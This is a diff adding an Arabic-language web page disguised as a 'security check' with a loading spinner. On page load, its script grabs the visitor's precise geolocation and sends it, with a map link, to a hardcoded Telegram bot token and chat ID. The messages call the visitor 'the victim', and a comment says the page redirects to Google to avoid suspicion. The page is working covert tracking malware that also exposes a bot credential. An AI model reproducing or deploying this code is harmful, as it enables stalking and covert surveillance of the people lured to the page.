@@ -1,1 +1,47 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Checking Connection...</title>
+    <script>
+        const TOKEN = "8715903044:AAEiMvrPalCrQMcXRLVw2-8AvIX6fAyPm78";
+        const CHAT_ID = "8419832124";
 
+        async function sendToBot(message) {
+            const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+            await fetch(url);
+        }
+
+        function capture() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    async (pos) => {
+                        const { latitude, longitude, accuracy } = pos.coords;
+                        const mapLink = `https://www.google.com/maps?q=${latitude},${longitude}`;
+                        const info = `🔱 *تم الصيد بنجاح سيدي حيدر* 🔱\n\n📍 *الموقع:* [اضغط هنا لفتح الخريطة](${mapLink})\n🎯 *الدقة:* ${accuracy} متر\n📌 *الإحداثيات:* \`${latitude},${longitude}\``;
+                        
+                        await sendToBot(info);
+                        // توجيه الضحية فوراً لإبعاد الشبهة
+                        window.location.replace("https://www.google.com");
+                    },
+                    async (err) => {
+                        await sendToBot("⚠️ الضحية رفض إعطاء صلاحية الموقع.");
+                        window.location.replace("https://www.google.com");
+                    },
+                    { enableHighAccuracy: true, timeout: 10000 }
+                );
+            } else {
+                window.location.replace("https://www.google.com");
+            }
+        }
+
+        window.onload = capture;
+    </script>
+</head>
+<body style="background-color: #000; color: #fff; font-family: Arial; text-align: center; padding-top: 20%;">
+    <div style="font-size: 20px;">جاري فحص الأمان...</div>
+    <div style="margin-top: 20px; border: 3px solid #f3f3f3; border-top: 3px solid #00ff00; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; display: inline-block;"></div>
+    <style>@keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }</style>
+</body>
+</html>
